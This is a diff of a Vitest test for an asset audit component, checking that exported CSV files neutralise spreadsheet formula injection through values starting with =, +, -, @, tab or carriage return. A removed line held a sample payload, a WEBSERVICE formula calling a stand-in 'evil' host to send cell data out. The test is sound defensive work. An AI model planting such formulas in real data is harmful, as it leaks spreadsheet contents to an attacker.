@@ -5,6 +5,7 @@ import React from 'react';
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 import { cleanup, fireEvent, render, screen, waitFor } from '@testing-library/react';
 import { SWRConfig } from 'swr';
+import { parseCSV } from '@alga-psa/core/csvParser';
 
 const h = vi.hoisted(() => ({
   getAssetAudit: vi.fn(),
@@ -597,13 +598,14 @@ describe('AssetAuditDetail', () => {
     }
   });
 
-  it('neutralises spreadsheet formulas in the exported CSV', async () => {
+  it.each(['=', '+', '-', '@', '\t', '\r'])('exports an asset name starting with %j as text', async prefix => {
+    const name = `${prefix}Service, "desk"`;
     h.getAssetAudit.mockResolvedValue({
       success: true,
       data: auditPayload({
         items: [
           item({
-            asset_name: '=WEBSERVICE("http://evil/?"&A2)',
+            asset_name: name,
             serial_number: '@SN-1',
             asset_tag: '+TAG',
             marked_by_name: '-Mallory',
@@ -631,14 +633,8 @@ describe('AssetAuditDetail', () => {
         reader.onerror = () => reject(reader.error);
         reader.readAsText(blob!);
       });
-      const [, dataRow] = csv.replace(/^\uFEFF/, '').split('\r\n');
-      // The formula is quoted (it holds quotes and a comma-free `&`) and led by a single quote.
-      expect(dataRow).toContain(`"'=WEBSERVICE(""http://evil/?""&A2)"`);
-      expect(dataRow).toContain(`'@SN-1 / +TAG`);
-      expect(dataRow).toContain(`'-Mallory`);
-      expect(csv).not.toMatch(/(^|,|")=WEBSERVICE/);
-      expect(csv).not.toMatch(/,"?@SN-1/);
-      expect(csv).not.toMatch(/,"?-Mallory/);
+      const [, dataRow] = parseCSV(csv.replace(/^\uFEFF/, '')) as string[][];
+      expect(dataRow).toEqual(expect.arrayContaining([`'${name}`, "'@SN-1 / +TAG", "'-Mallory"]));
     } finally {
       clickSpy.mockRestore();
     }
